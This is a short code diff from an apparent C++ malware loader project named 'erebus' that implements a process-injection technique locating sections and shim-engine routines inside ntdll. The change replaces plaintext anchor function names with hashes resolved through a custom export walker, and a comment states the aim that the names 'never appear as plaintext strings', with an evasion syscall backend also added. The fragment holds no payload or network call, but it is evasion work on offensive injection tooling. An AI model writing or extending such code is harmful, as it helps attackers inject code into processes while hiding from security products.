@@ -1,4 +1,5 @@
 #include "../../include/loader.hpp"
+#include "../../include/evasion/syscall_backend.hpp"
 
 namespace erebus {
 #if CONFIG_INJECTION_TYPE == 3
@@ -105,18 +106,18 @@ namespace erebus {
 		if (!CascadeFindSections(ntdll, &text_sec, &mrdata_sec, &data_sec))
 			return FALSE;
 
-		struct { const char* anchor; int ret_count; } anchors[] = {
+		struct { ULONG anchorHash; int ret_count; } anchors[] = {
 			// Win11: 6 function ends below LdrpLoadShimEngine
-			{ "RtlUnlockMemoryBlockLookaside", 6 },
+			{ H("RtlUnlockMemoryBlockLookaside"), 6 },
 			// Win10 fallback: 2 function ends (LdrpInitShimEngine -> LdrpLoadShimEngine)
-			{ "RtlQueryDepthSList", 2 },
+			{ H("RtlQueryDepthSList"), 2 },
 		};
 
 		for (int a = 0; a < sizeof(anchors) / sizeof(anchors[0]); a++)
 		{
 			// Resolve the anchor through the project's hashed export-table walker
 			// so the anchor names never appear as plaintext strings.
-			FARPROC anchor = erebus::GetProcAddressC(ntdll, H(anchors[a].anchor));
+			FARPROC anchor = erebus::GetProcAddressC(ntdll, anchors[a].anchorHash);
 			if (!anchor)
 				continue;
 
